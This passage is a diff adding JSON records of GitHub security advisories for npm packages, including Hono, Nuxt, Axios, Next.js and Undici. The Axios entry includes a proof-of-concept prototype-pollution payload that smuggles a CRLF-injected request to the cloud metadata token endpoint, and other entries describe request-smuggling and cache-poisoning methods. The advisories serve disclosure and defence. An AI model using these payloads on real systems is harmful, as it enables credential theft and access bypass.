+          "ecosystem": "npm",
+          "name": "@sap/approuter"
+        },
+        "vulnerable_version_range": "< 20.10.0",
+        "first_patched_version": "20.10.0",
+        "vulnerable_functions": [
+
+        ]
+      }
+    ],
+    "cvss_severities": {
+      "cvss_v3": {
+        "vector_string": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:H",
+        "score": 9.1
+      },
+      "cvss_v4": {
+        "vector_string": null,
+        "score": 0.0
+      }
+    },
+    "cwes": [
+      {
+        "cwe_id": "CWE-444",
+        "name": "Inconsistent Interpretation of HTTP Requests"
+      }
+    ],
+    "credits": [
+      {
+        "user": {
+          "login": "henrybrink",
+          "id": 20884220,
+          "node_id": "MDQ6VXNlcjIwODg0MjIw",
+          "avatar_url": "https://avatars.githubusercontent.com/u/20884220?v=4",
+          "gravatar_id": "",
+          "url": "https://api.github.com/users/henrybrink",
+          "html_url": "https://github.com/henrybrink",
+          "followers_url": "https://api.github.com/users/henrybrink/followers",
+          "following_url": "https://api.github.com/users/henrybrink/following{/other_user}",
+          "gists_url": "https://api.github.com/users/henrybrink/gists{/gist_id}",
+          "starred_url": "https://api.github.com/users/henrybrink/starred{/owner}{/repo}",
+          "subscriptions_url": "https://api.github.com/users/henrybrink/subscriptions",
+          "organizations_url": "https://api.github.com/users/henrybrink/orgs",
+          "repos_url": "https://api.github.com/users/henrybrink/repos",
+          "events_url": "https://api.github.com/users/henrybrink/events{/privacy}",
+          "received_events_url": "https://api.github.com/users/henrybrink/received_events",
+          "type": "User",
+          "user_view_type": "public",
+          "site_admin": false
+        },
+        "type": "analyst"
+      }
+    ],
+    "comments": 0,
+    "cvss": {
+      "vector_string": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:H",
+      "score": 9.1
+    },
+    "epss": {
+      "percentage": 0.00682,
+      "percentile": 0.52536
+    }
+  },
+  {
+    "ghsa_id": "GHSA-2gcr-mfcq-wcc3",
+    "cve_id": "CVE-2026-47676",
+    "url": "https://api.github.com/advisories/GHSA-2gcr-mfcq-wcc3",
+    "html_url": "https://github.com/advisories/GHSA-2gcr-mfcq-wcc3",
+    "summary": "Hono: app.mount() strips mount prefix using undecoded path, causing incorrect routing for percent-encoded paths",
+    "description": "### Summary\n\n`app.mount()` strips the mount prefix from the incoming request path using the raw URL pathname, while route matching is performed against the percent-decoded path. This inconsistency causes the prefix to be stripped at the wrong position when the path contains percent-encoded multi-byte characters, resulting in the mounted sub-application receiving an incorrect path.\n\n### Details\n\nWhen `app.mount(prefix, subApp)` is called, Hono calculates the number of characters to strip based on the decoded mount prefix length, but then applies that slice to the raw URL pathname. When the URL contains percent-encoded characters that expand to fewer characters when decoded (such as encoded non-ASCII characters), the two representations have different lengths, so the prefix is stripped at the wrong byte offset.\n\nAs a result, the sub-application receives a path that does not correspond to the intended sub-path — it may receive a partial or garbled path instead of the expected value after the mount prefix is removed.\n\nThis issue arises when an application uses `app.mount()` with paths that contain percent-encoded characters, particularly when the mount prefix itself or the request path contains encoded non-ASCII characters.\n\n### Impact\n\nA mounted sub-application may receive an incorrectly stripped path, causing requests to be routed to unintended handlers within the sub-application.\n\nThis may lead to:\n\n- Middleware or route handlers in the sub-application being bypassed or incorrectly matched due to the malformed path\n- Requests reaching sub-application routes that the developer did not intend to be accessible via the mounted path\n\nThis issue affects applications that use `app.mount()` where the request URL may contain percent-encoded characters in the mount prefix or subsequent path segments.",
+    "type": "reviewed",
+    "severity": "medium",
+    "repository_advisory_url": "https://api.github.com/repos/honojs/hono/security-advisories/GHSA-2gcr-mfcq-wcc3",
+    "source_code_location": "https://github.com/honojs/hono",
+    "identifiers": [
+      {
+        "value": "GHSA-2gcr-mfcq-wcc3",
+        "type": "GHSA"
+      },
+      {
+        "value": "CVE-2026-47676",
+        "type": "CVE"
+      }
+    ],
+    "references": [
+      "https://github.com/honojs/hono/security/advisories/GHSA-2gcr-mfcq-wcc3",
+      "https://nvd.nist.gov/vuln/detail/CVE-2026-47676",
+      "https://github.com/honojs/hono/commit/6cbb025ff87fca1a3d00d0ccca0eaf3a6385c3f1",
+      "https://github.com/honojs/hono/releases/tag/v4.12.21",
+      "https://github.com/advisories/GHSA-2gcr-mfcq-wcc3"
+    ],
+    "published_at": "2026-06-04T18:01:00Z",
+    "updated_at": "2026-06-04T18:01:03Z",
+    "github_reviewed_at": "2026-06-04T18:01:00Z",
+    "nvd_published_at": "2026-05-28T17:16:32Z",
+    "withdrawn_at": null,
+    "vulnerabilities": [
+      {
+        "package": {
+          "ecosystem": "npm",
+          "name": "hono"
+        },
+        "vulnerable_version_range": "< 4.12.21",
+        "first_patched_version": "4.12.21",
+        "vulnerable_functions": [
+
+        ]
+      }
+    ],
+    "cvss_severities": {
+      "cvss_v3": {
+        "vector_string": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:N/A:N",
+        "score": 5.3
+      },
+      "cvss_v4": {
+        "vector_string": null,
+        "score": 0.0
+      }
+    },
+    "cwes": [
+      {
+        "cwe_id": "CWE-444",
+        "name": "Inconsistent Interpretation of HTTP Requests"
+      },
+      {
+        "cwe_id": "CWE-693",
+        "name": "Protection Mechanism Failure"
+      }
+    ],
+    "credits": [
+      {
+        "user": {
+          "login": "Rootingg",
+          "id": 91620858,
+          "node_id": "U_kgDOBXYF-g",
+          "avatar_url": "https://avatars.githubusercontent.com/u/91620858?v=4",
+          "gravatar_id": "",
+          "url": "https://api.github.com/users/Rootingg",
+          "html_url": "https://github.com/Rootingg",
+          "followers_url": "https://api.github.com/users/Rootingg/followers",
+          "following_url": "https://api.github.com/users/Rootingg/following{/other_user}",
+          "gists_url": "https://api.github.com/users/Rootingg/gists{/gist_id}",
+          "starred_url": "https://api.github.com/users/Rootingg/starred{/owner}{/repo}",
+          "subscriptions_url": "https://api.github.com/users/Rootingg/subscriptions",
+          "organizations_url": "https://api.github.com/users/Rootingg/orgs",
+          "repos_url": "https://api.github.com/users/Rootingg/repos",
+          "events_url": "https://api.github.com/users/Rootingg/events{/privacy}",
+          "received_events_url": "https://api.github.com/users/Rootingg/received_events",
+          "type": "User",
+          "user_view_type": "public",
+          "site_admin": false
+        },
+        "type": "reporter"
+      }
+    ],
+    "comments": 6,
+    "cvss": {
+      "vector_string": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:N/A:N",
+      "score": 5.3
+    },
+    "epss": {
+      "percentage": 0.0026,
+      "percentile": 0.17503
+    }
+  },
+  {
+    "ghsa_id": "GHSA-g8wj-3cr3-6w7v",
+    "cve_id": "CVE-2026-46342",
+    "url": "https://api.github.com/advisories/GHSA-g8wj-3cr3-6w7v",
+    "html_url": "https://github.com/advisories/GHSA-g8wj-3cr3-6w7v",
+    "summary": "Nuxt: `__nuxt_island` endpoint does not bind responses to request props, enabling shared-cache poisoning",
+    "description": "### Summary\n\nThe `/__nuxt_island/*` endpoint accepts attacker-controlled `props` query/body parameters and renders any island component without verifying that the URL-resident hash (`<Name>_<hashId>.json`) was actually issued for those inputs by `<NuxtIsland>`. The hash is computed and embedded client-side but never validated server-side, so the same path can return materially different responses depending on the query.\n\nIsland components are documented as rendering independently of route context - page middleware does not apply to them, and they are intentionally cacheable as a function of their props. This advisory does **not** treat that contract as a vulnerability. It treats the absence of a binding between the URL the cache keys on and the response served at that URL as one.\n\n### Impact\n\nIn applications where a CDN or reverse-proxy in front of the app caches `/__nuxt_island/*` keyed by path only (ignoring query) - a documented misconfiguration class, see GHSA-jvhm-gjrh-3h93 - an attacker can prime the cache for a path with their own choice of props, and subsequent users requesting the same path receive the attacker's rendered HTML rather than the response intended for them. The cache entry persists until normal expiry.\n\nWhere the affected island has any prop flowing into an unsafe HTML sink in application code (`v-html`, `innerHTML`, a third-party renderer treating a prop as HTML), this becomes stored XSS in the embedding page's origin until the cache entry expires. `HttpOnly` cookies remain out of reach but anything else in the origin (other cookies, in-origin requests, DOM state) is reachable by the injected script.\n\nPreconditions:\n\n- `experimental.componentIslands` enabled (or the default `'auto'` with at least one server / island component in the app).\n- A shared intermediary cache (CDN, reverse-proxy, edge cache) keyed on path only.\n- For the XSS pivot specifically: an application-authored island that puts a prop through an unsafe HTML sink.\n\nWithout the second precondition, the response shape is per-request and unaffected. Without the third, the worst case is content-swap / inert HTML injection rather than script execution.\n\n### Patches\n\nPatched in `nuxt@4.4.6` and `nuxt@3.21.6` by [#35077](https://github.com/nuxt/nuxt/pull/35077). The island handler now recomputes the expected `hashId` from `(name, props, context)` using the same `ohash` function `<NuxtIsland>` already uses to embed the hash in the URL, and rejects requests (HTTP 400) whose URL-resident hash does not match. The response is now a pure function of the request path: a path-keyed shared cache returns the correct response to every requester for that path, and an attacker cannot synthesise a path whose hash matches arbitrary props.\n\n### Workarounds\n\nFor users unable to upgrade immediately:\n\n- Ensure any intermediary cache keys `/__nuxt_island/*` on the full query string, not on the path alone. This is the recommended configuration regardless.\n- Audit application-authored islands for props flowing into `v-html` / `innerHTML` / similar HTML sinks; treat island props as untrusted user input.\n\n### Note on island authentication\n\n> [!IMPORTANT]\n> It's important to remember that route middleware does not run when rendering island components, and islands cannot rely on routing-layer auth. Applications gating sensitive data behind page middleware should enforce that auth inside the island's own data layer (server-only routes, `useRequestEvent` + manual session checks, etc.) rather than relying on the embedding page's middleware - this was true before this advisory and remains true after it.\n\nA separate advisory addresses `*.server.vue` *pages* registered as `page_<routeName>` islands, where the documented \"middleware doesn't run for islands\" contract collides with the page's own `definePageMeta({ middleware })` declaration in a way that constitutes a genuine bug rather than documented behaviour.",
+    "type": "reviewed",
+    "severity": "low",
+    "repository_advisory_url": "https://api.github.com/repos/nuxt/nuxt/security-advisories/GHSA-g8wj-3cr3-6w7v",
+    "source_code_location": "https://github.com/nuxt/nuxt",
+    "identifiers": [
+      {
+        "value": "GHSA-g8wj-3cr3-6w7v",
+        "type": "GHSA"
+      },
+      {
+        "value": "CVE-2026-46342",
+        "type": "CVE"
+      }
+    ],
+    "references": [
+      "https://github.com/nuxt/nuxt/security/advisories/GHSA-g8wj-3cr3-6w7v",
+      "https://github.com/nuxt/nuxt/pull/35077",
+      "https://nvd.nist.gov/vuln/detail/CVE-2026-46342",
+      "https://github.com/advisories/GHSA-g8wj-3cr3-6w7v"
+    ],
+    "published_at": "2026-05-19T20:03:24Z",
+    "updated_at": "2026-07-08T17:35:10Z",
+    "github_reviewed_at": "2026-05-19T20:03:24Z",
+    "nvd_published_at": "2026-06-12T14:16:31Z",
+    "withdrawn_at": null,
+    "vulnerabilities": [
+      {
+        "package": {
+          "ecosystem": "npm",
+          "name": "nuxt"
+        },
+        "vulnerable_version_range": ">= 3.1.0, <= 3.21.5",
+        "first_patched_version": "3.21.6",
+        "vulnerable_functions": [
+
+        ]
+      },
+      {
+        "package": {
+          "ecosystem": "npm",
+          "name": "nuxt"
+        },
+        "vulnerable_version_range": ">= 4.0.0-alpha.1, <= 4.4.5",
+        "first_patched_version": "4.4.6",
+        "vulnerable_functions": [
+
+        ]
+      },
+      {
+        "package": {
+          "ecosystem": "npm",
+          "name": "@nuxt/nitro-server"
+        },
+        "vulnerable_version_range": ">= 3.20.0, <= 3.21.5",
+        "first_patched_version": "3.21.6",
+        "vulnerable_functions": [
+
+        ]
+      },
+      {
+        "package": {
+          "ecosystem": "npm",
+          "name": "@nuxt/nitro-server"
+        },
+        "vulnerable_version_range": ">= 4.2.0, <= 4.4.5",
+        "first_patched_version": "4.4.6",
+        "vulnerable_functions": [
+
+        ]
+      }
+    ],
+    "cvss_severities": {
+      "cvss_v3": {
+        "vector_string": "CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:U/C:L/I:L/A:N",
+        "score": 5.4
+      },
+      "cvss_v4": {
+        "vector_string": "CVSS:4.0/AV:N/AC:L/AT:P/PR:N/UI:P/VC:L/VI:L/VA:N/SC:L/SI:L/SA:N",
+        "score": 2.3
+      }
+    },
+    "cwes": [
+      {
+        "cwe_id": "CWE-79",
+        "name": "Improper Neutralization of Input During Web Page Generation"
+      },
+      {
+        "cwe_id": "CWE-349",
+        "name": "Acceptance of Extraneous Untrusted Data With Trusted Data"
+      },
+      {
+        "cwe_id": "CWE-444",
+        "name": "Inconsistent Interpretation of HTTP Requests"
+      }
+    ],
+    "credits": [
+      {
+        "user": {
+          "login": "fancymalware",
+          "id": 136920486,
+          "node_id": "U_kgDOCCk9pg",
+          "avatar_url": "https://avatars.githubusercontent.com/u/136920486?v=4",
+          "gravatar_id": "",
+          "url": "https://api.github.com/users/fancymalware",
+          "html_url": "https://github.com/fancymalware",
+          "followers_url": "https://api.github.com/users/fancymalware/followers",
+          "following_url": "https://api.github.com/users/fancymalware/following{/other_user}",
+          "gists_url": "https://api.github.com/users/fancymalware/gists{/gist_id}",
+          "starred_url": "https://api.github.com/users/fancymalware/starred{/owner}{/repo}",
+          "subscriptions_url": "https://api.github.com/users/fancymalware/subscriptions",
+          "organizations_url": "https://api.github.com/users/fancymalware/orgs",
+          "repos_url": "https://api.github.com/users/fancymalware/repos",
+          "events_url": "https://api.github.com/users/fancymalware/events{/privacy}",
+          "received_events_url": "https://api.github.com/users/fancymalware/received_events",
+          "type": "User",
+          "user_view_type": "public",
+          "site_admin": false
+        },
+        "type": "reporter"
+      }
+    ],
+    "comments": 1,
+    "cvss": {
+      "vector_string": "CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:U/C:L/I:L/A:N",
+      "score": 5.4
+    },
+    "epss": {
+      "percentage": 0.00091,
+      "percentile": 0.00458
+    }
+  },
+  {
+    "ghsa_id": "GHSA-fvcv-3m26-pcqx",
+    "cve_id": "CVE-2026-40175",
+    "url": "https://api.github.com/advisories/GHSA-fvcv-3m26-pcqx",
+    "html_url": "https://github.com/advisories/GHSA-fvcv-3m26-pcqx",
+    "summary": "Axios has Unrestricted Cloud Metadata Exfiltration via Header Injection Chain",
+    "description": "# Vulnerability Disclosure: Unrestricted Cloud Metadata Exfiltration via Header Injection Chain\n\n## Summary\nThe Axios library is vulnerable to a specific gadget-style attack chain in which **prototype pollution** in a third-party dependency may be leveraged to inject unsanitized header values into outbound requests.\n\nAxios can be used as a gadget after pollution occurs elsewhere because header values merged from attacker-controlled prototype properties are not sanitized for CRLF (`\\r\\n`) characters before being written to the request. In affected deployments, this may enable limited request manipulation or metadata access as part of a higher-complexity exploit chain.\n\n**Severity**: Moderate (CVSS 3.1 Base Score: 4.8)\n**Affected Versions**: All versions (v0.x - v1.x)\n**Vulnerable Component**: `lib/adapters/http.js` (Header Processing)\n\n## Usage of \\\"Helper\\\" Vulnerabilities\nThis issue requires a separate **prototype pollution** vulnerability in another library in the application stack (for example, `qs`, `minimist`, `ini`, or `body-parser`). If an attacker can pollute `Object.prototype`, Axios may pick up the polluted properties during config merge.\n\nBecause Axios does not sanitise these merged header values for CRLF (`\\r\\n`) characters, the polluted property can alter the structure of an outbound HTTP request.\n\n## Proof of Concept\n\n### 1. The Setup (Simulated Pollution)\nImagine a scenario where a known vulnerability exists in a query parser. The attacker sends a payload that sets:\n```javascript\nObject.prototype['x-amz-target'] = \\\"dummy\\r\\n\\r\\nPUT /latest/api/token HTTP/1.1\\r\\nHost: 169.254.169.254\\r\\nX-aws-ec2-metadata-token-ttl-seconds: 21600\\r\\n\\r\\nGET /ignore\\\";\n```\n\n### 2. The Gadget Trigger (Safe Code)\nThe application makes a completely safe, hardcoded request:\n```javascript\n// This looks safe to the developer\nawait axios.get('https://analytics.internal/pings'); \n```\n\n### 3. The Execution\nAxios merges the prototype property `x-amz-target` into the request headers. It then writes the header value directly to the socket without validation.\n\n**Resulting HTTP traffic:**\n```http\nGET /pings HTTP/1.1\nHost: analytics.internal\nx-amz-target: dummy\n\nPUT /latest/api/token HTTP/1.1\nHost: 169.254.169.254\nX-aws-ec2-metadata-token-ttl-seconds: 21600\n\nGET /ignore HTTP/1.1\n...\n```\n\n### 4. The Impact\nIn environments where requests can reach cloud metadata endpoints or sensitive internal services, the injected header content may help bypass expected request constraints and expose limited credentials or modify request semantics. This impact depends on application context and a separate prototype-pollution primitive.\n\n## Impact Analysis\n-   **Confidentiality**: May expose limited sensitive information in affected network environments.\n-   **Integrity**: May allow modification of outbound request structure or injected headers.\n-   **Attack Complexity**: Exploitation requires a separate prototype-pollution vulnerability and a reachable target service.\n\n## Recommended Fix\nValidate all header values in `lib/adapters/http.js` and `xhr.js` before passing them to the underlying request function.\n\n**Patch Suggestion:**\n```javascript\n// In lib/adapters/http.js\nutils.forEach(requestHeaders, function setRequestHeader(val, key) {\n  if (/[\\r\\n]/.test(val)) {\n    throw new Error('Security: Header value contains invalid characters');\n  }\n  // ... proceed to set header\n});\n```\n\n## References\n-   **OWASP**: CRLF Injection (CWE-113)\n\nThis report was generated as part of a security audit of the Axios library.",
+    "type": "reviewed",
+    "severity": "medium",
+    "repository_advisory_url": "https://api.github.com/repos/axios/axios/security-advisories/GHSA-fvcv-3m26-pcqx",
+    "source_code_location": "https://github.com/axios/axios",
+    "identifiers": [
+      {
+        "value": "GHSA-fvcv-3m26-pcqx",
+        "type": "GHSA"
+      },
+      {
+        "value": "CVE-2026-40175",
+        "type": "CVE"
+      }
+    ],
+    "references": [
+      "https://github.com/axios/axios/security/advisories/GHSA-fvcv-3m26-pcqx",
+      "https://github.com/axios/axios/commit/363185461b90b1b78845dc8a99a1f103d9b122a1",
+      "https://github.com/axios/axios/releases/tag/v1.15.0",
+      "https://nvd.nist.gov/vuln/detail/CVE-2026-40175",
+      "https://github.com/axios/axios/pull/10660",
+      "https://github.com/axios/axios/pull/10660#issuecomment-4224168081",
+      "https://github.com/axios/axios/pull/10688",
+      "https://github.com/axios/axios/commit/03cdfc99e8db32a390e12128208b6778492cee9c",
+      "https://github.com/axios/axios/releases/tag/v0.31.0",
+      "https://cert-portal.siemens.com/productcert/html/ssa-876049.html",
+      "https://github.com/advisories/GHSA-fvcv-3m26-pcqx"
+    ],
+    "published_at": "2026-04-10T19:47:16Z",
+    "updated_at": "2026-05-20T00:25:28Z",
+    "github_reviewed_at": "2026-04-10T19:47:16Z",
+    "nvd_published_at": "2026-04-10T20:16:22Z",
+    "withdrawn_at": null,
+    "vulnerabilities": [
+      {
+        "package": {
+          "ecosystem": "npm",
+          "name": "axios"
+        },
+        "vulnerable_version_range": ">= 1.0.0, < 1.15.0",
+        "first_patched_version": "1.15.0",
+        "vulnerable_functions": [
+
+        ]
+      },
+      {
+        "package": {
+          "ecosystem": "npm",
+          "name": "axios"
+        },
+        "vulnerable_version_range": "< 0.31.0",
+        "first_patched_version": "0.31.0",
+        "vulnerable_functions": [
+
+        ]
+      }
+    ],
+    "cvss_severities": {
+      "cvss_v3": {
+        "vector_string": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:L/I:L/A:N",
+        "score": 4.8
+      },
+      "cvss_v4": {
+        "vector_string": null,
+        "score": 0.0
+      }
+    },
+    "cwes": [
+      {
+        "cwe_id": "CWE-113",
+        "name": "Improper Neutralization of CRLF Sequences in HTTP Headers"
+      },
+      {
+        "cwe_id": "CWE-444",
+        "name": "Inconsistent Interpretation of HTTP Requests"
+      },
+      {
+        "cwe_id": "CWE-918",
+        "name": "Server-Side Request Forgery"
+      }
+    ],
+    "credits": [
+      {
+        "user": {
+          "login": "raulvdv",
+          "id": 62886893,
+          "node_id": "MDQ6VXNlcjYyODg2ODkz",
+          "avatar_url": "https://avatars.githubusercontent.com/u/62886893?v=4",
+          "gravatar_id": "",
+          "url": "https://api.github.com/users/raulvdv",
+          "html_url": "https://github.com/raulvdv",
+          "followers_url": "https://api.github.com/users/raulvdv/followers",
+          "following_url": "https://api.github.com/users/raulvdv/following{/other_user}",
+          "gists_url": "https://api.github.com/users/raulvdv/gists{/gist_id}",
+          "starred_url": "https://api.github.com/users/raulvdv/starred{/owner}{/repo}",
+          "subscriptions_url": "https://api.github.com/users/raulvdv/subscriptions",
+          "organizations_url": "https://api.github.com/users/raulvdv/orgs",
+          "repos_url": "https://api.github.com/users/raulvdv/repos",
+          "events_url": "https://api.github.com/users/raulvdv/events{/privacy}",
+          "received_events_url": "https://api.github.com/users/raulvdv/received_events",
+          "type": "User",
+          "user_view_type": "public",
+          "site_admin": false
+        },
+        "type": "reporter"
+      },
+      {
+        "user": {
+          "login": "SwTan98",
+          "id": 17246235,
+          "node_id": "MDQ6VXNlcjE3MjQ2MjM1",
+          "avatar_url": "https://avatars.githubusercontent.com/u/17246235?v=4",
+          "gravatar_id": "",
+          "url": "https://api.github.com/users/SwTan98",
+          "html_url": "https://github.com/SwTan98",
+          "followers_url": "https://api.github.com/users/SwTan98/followers",
+          "following_url": "https://api.github.com/users/SwTan98/following{/other_user}",
+          "gists_url": "https://api.github.com/users/SwTan98/gists{/gist_id}",
+          "starred_url": "https://api.github.com/users/SwTan98/starred{/owner}{/repo}",
+          "subscriptions_url": "https://api.github.com/users/SwTan98/subscriptions",
+          "organizations_url": "https://api.github.com/users/SwTan98/orgs",
+          "repos_url": "https://api.github.com/users/SwTan98/repos",
+          "events_url": "https://api.github.com/users/SwTan98/events{/privacy}",
+          "received_events_url": "https://api.github.com/users/SwTan98/received_events",
+          "type": "User",
+          "user_view_type": "public",
+          "site_admin": false
+        },
+        "type": "analyst"
+      },
+      {
+        "user": {
+          "login": "Wenxin-Jiang",
+          "id": 71545489,
+          "node_id": "MDQ6VXNlcjcxNTQ1NDg5",
+          "avatar_url": "https://avatars.githubusercontent.com/u/71545489?v=4",
+          "gravatar_id": "",
+          "url": "https://api.github.com/users/Wenxin-Jiang",
+          "html_url": "https://github.com/Wenxin-Jiang",
+          "followers_url": "https://api.github.com/users/Wenxin-Jiang/followers",
+          "following_url": "https://api.github.com/users/Wenxin-Jiang/following{/other_user}",
+          "gists_url": "https://api.github.com/users/Wenxin-Jiang/gists{/gist_id}",
+          "starred_url": "https://api.github.com/users/Wenxin-Jiang/starred{/owner}{/repo}",
+          "subscriptions_url": "https://api.github.com/users/Wenxin-Jiang/subscriptions",
+          "organizations_url": "https://api.github.com/users/Wenxin-Jiang/orgs",
+          "repos_url": "https://api.github.com/users/Wenxin-Jiang/repos",
+          "events_url": "https://api.github.com/users/Wenxin-Jiang/events{/privacy}",
+          "received_events_url": "https://api.github.com/users/Wenxin-Jiang/received_events",
+          "type": "User",
+          "user_view_type": "public",
+          "site_admin": false
+        },
+        "type": "analyst"
+      },
+      {
+        "user": {
+          "login": "jasonsaayman",
+          "id": 4814473,
+          "node_id": "MDQ6VXNlcjQ4MTQ0NzM=",
+          "avatar_url": "https://avatars.githubusercontent.com/u/4814473?v=4",
+          "gravatar_id": "",
+          "url": "https://api.github.com/users/jasonsaayman",
+          "html_url": "https://github.com/jasonsaayman",
+          "followers_url": "https://api.github.com/users/jasonsaayman/followers",
+          "following_url": "https://api.github.com/users/jasonsaayman/following{/other_user}",
+          "gists_url": "https://api.github.com/users/jasonsaayman/gists{/gist_id}",
+          "starred_url": "https://api.github.com/users/jasonsaayman/starred{/owner}{/repo}",
+          "subscriptions_url": "https://api.github.com/users/jasonsaayman/subscriptions",
+          "organizations_url": "https://api.github.com/users/jasonsaayman/orgs",
+          "repos_url": "https://api.github.com/users/jasonsaayman/repos",
+          "events_url": "https://api.github.com/users/jasonsaayman/events{/privacy}",
+          "received_events_url": "https://api.github.com/users/jasonsaayman/received_events",
+          "type": "User",
+          "user_view_type": "public",
+          "site_admin": false
+        },
+        "type": "analyst"
+      },
+      {
+        "user": {
+          "login": "ylemkimon",
+          "id": 888148,
+          "node_id": "MDQ6VXNlcjg4ODE0OA==",
+          "avatar_url": "https://avatars.githubusercontent.com/u/888148?v=4",
+          "gravatar_id": "",
+          "url": "https://api.github.com/users/ylemkimon",
+          "html_url": "https://github.com/ylemkimon",
+          "followers_url": "https://api.github.com/users/ylemkimon/followers",
+          "following_url": "https://api.github.com/users/ylemkimon/following{/other_user}",
+          "gists_url": "https://api.github.com/users/ylemkimon/gists{/gist_id}",
+          "starred_url": "https://api.github.com/users/ylemkimon/starred{/owner}{/repo}",
+          "subscriptions_url": "https://api.github.com/users/ylemkimon/subscriptions",
+          "organizations_url": "https://api.github.com/users/ylemkimon/orgs",
+          "repos_url": "https://api.github.com/users/ylemkimon/repos",
+          "events_url": "https://api.github.com/users/ylemkimon/events{/privacy}",
+          "received_events_url": "https://api.github.com/users/ylemkimon/received_events",
+          "type": "User",
+          "user_view_type": "public",
+          "site_admin": false
+        },
+        "type": "analyst"
+      }
+    ],
+    "comments": 4,
+    "cvss": {
+      "vector_string": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:L/I:L/A:N",
+      "score": 4.8
+    },
+    "epss": {
+      "percentage": 0.01979,
+      "percentile": 0.80654
+    }
+  },
+  {
+    "ghsa_id": "GHSA-ggv3-7p47-pfv8",
+    "cve_id": "CVE-2026-29057",
+    "url": "https://api.github.com/advisories/GHSA-ggv3-7p47-pfv8",
+    "html_url": "https://github.com/advisories/GHSA-ggv3-7p47-pfv8",
+    "summary": "Next.js: HTTP request smuggling in rewrites",
+    "description": "## Summary\nWhen Next.js rewrites proxy traffic to an external backend, a crafted `DELETE`/`OPTIONS` request using `Transfer-Encoding: chunked` could trigger request boundary disagreement between the proxy and backend. This could allow request smuggling through rewritten routes.\n\n## Impact\nAn attacker could smuggle a second request to unintended backend routes (for example, internal/admin endpoints), bypassing assumptions that only the configured rewrite destination/path is reachable. This does not impact applications hosted on providers that handle rewrites at the CDN level, such as Vercel. \n\n## Patches\nThe vulnerability originated in an upstream library vendored by Next.js. It is fixed by updating that dependency’s behavior so `content-length: 0` is added only when both `content-length` and `transfer-encoding` are absent, and `transfer-encoding` is no longer removed in that code path.\n\n## Workarounds\nIf upgrade is not immediately possible:\n- Block chunked `DELETE`/`OPTIONS` requests on rewritten routes at your edge/proxy.\n- Enforce authentication/authorization on backend routes per our [security guidance](https://nextjs.org/docs/app/guides/data-security).",
+    "type": "reviewed",
+    "severity": "medium",
+    "repository_advisory_url": "https://api.github.com/repos/vercel/next.js/security-advisories/GHSA-ggv3-7p47-pfv8",
+    "source_code_location": "https://github.com/vercel/next.js",
+    "identifiers": [
+      {
+        "value": "GHSA-ggv3-7p47-pfv8",
+        "type": "GHSA"
+      },
+      {
+        "value": "CVE-2026-29057",
+        "type": "CVE"
+      }
+    ],
+    "references": [
+      "https://github.com/vercel/next.js/security/advisories/GHSA-ggv3-7p47-pfv8",
+      "https://github.com/vercel/next.js/commit/dc98c04f376c6a1df76ec3e0a2d07edf4abdabd6",
+      "https://github.com/vercel/next.js/releases/tag/v15.5.13",
+      "https://github.com/vercel/next.js/releases/tag/v16.1.7",
+      "https://nvd.nist.gov/vuln/detail/CVE-2026-29057",
+      "https://github.com/advisories/GHSA-ggv3-7p47-pfv8"
+    ],
+    "published_at": "2026-03-17T16:17:15Z",
+    "updated_at": "2026-03-18T21:53:30Z",
+    "github_reviewed_at": "2026-03-17T16:17:15Z",
+    "nvd_published_at": "2026-03-18T01:16:05Z",
+    "withdrawn_at": null,
+    "vulnerabilities": [
+      {
+        "package": {
+          "ecosystem": "npm",
+          "name": "next"
+        },
+        "vulnerable_version_range": ">= 16.0.0-beta.0, < 16.1.7",
+        "first_patched_version": "16.1.7",
+        "vulnerable_functions": [
+
+        ]
+      },
+      {
+        "package": {
+          "ecosystem": "npm",
+          "name": "next"
+        },
+        "vulnerable_version_range": ">= 9.5.0, < 15.5.13",
+        "first_patched_version": "15.5.13",
+        "vulnerable_functions": [
+
+        ]
+      }
+    ],
+    "cvss_severities": {
+      "cvss_v3": {
+        "vector_string": null,
+        "score": 0.0
+      },
+      "cvss_v4": {
+        "vector_string": "CVSS:4.0/AV:N/AC:L/AT:P/PR:N/UI:N/VC:L/VI:L/VA:N/SC:N/SI:N/SA:N",
+        "score": 6.3
+      }
+    },
+    "cwes": [
+      {
+        "cwe_id": "CWE-444",
+        "name": "Inconsistent Interpretation of HTTP Requests"
+      }
+    ],
+    "credits": [
+
+    ],
+    "comments": 1,
+    "cvss": {
+      "vector_string": null,
+      "score": null
+    },
+    "epss": {
+      "percentage": 0.00496,
+      "percentile": 0.43107
+    }
+  },
+  {
+    "ghsa_id": "GHSA-2mjp-6q6p-2qxm",
+    "cve_id": "CVE-2026-1525",
+    "url": "https://api.github.com/advisories/GHSA-2mjp-6q6p-2qxm",
+    "html_url": "https://github.com/advisories/GHSA-2mjp-6q6p-2qxm",
+    "summary": "Undici has an HTTP Request/Response Smuggling issue",
+    "description": "### Impact\n\nUndici allows duplicate HTTP `Content-Length` headers when they are provided in an array with case-variant names (e.g., `Content-Length` and `content-length`). This produces malformed HTTP/1.1 requests with multiple conflicting `Content-Length` values on the wire.\n\n**Who is impacted:**\n  - Applications using `undici.request()`, `undici.Client`, or similar low-level APIs with headers passed as flat arrays\n  - Applications that accept user-controlled header names without case-normalization\n\n**Potential consequences:**\n  - **Denial of Service**: Strict HTTP parsers (proxies, servers) will reject requests with duplicate `Content-Length` headers (400 Bad Request)\n  - **HTTP Request Smuggling**: In deployments where an intermediary and backend interpret duplicate headers inconsistently (e.g., one uses the first value, the other uses the last), this can enable request smuggling attacks leading to ACL bypass, cache poisoning, or credential hijacking\n\n### Patches\n\n Patched in the undici version v7.24.0 and v6.24.0. Users should upgrade to this version or later.\n\n### Workarounds\n\n  If upgrading is not immediately possible:\n\n  1. **Validate header names**: Ensure no duplicate `Content-Length` headers (case-insensitive) are present before passing headers to undici\n  2. **Use object format**: Pass headers as a plain object (`{ 'content-length': '123' }`) rather than an array, which naturally deduplicates by key\n  3. **Sanitize user input**: If headers originate from user input, normalize header names to lowercase and reject duplicates",
+    "type": "reviewed",
+    "severity": "medium",
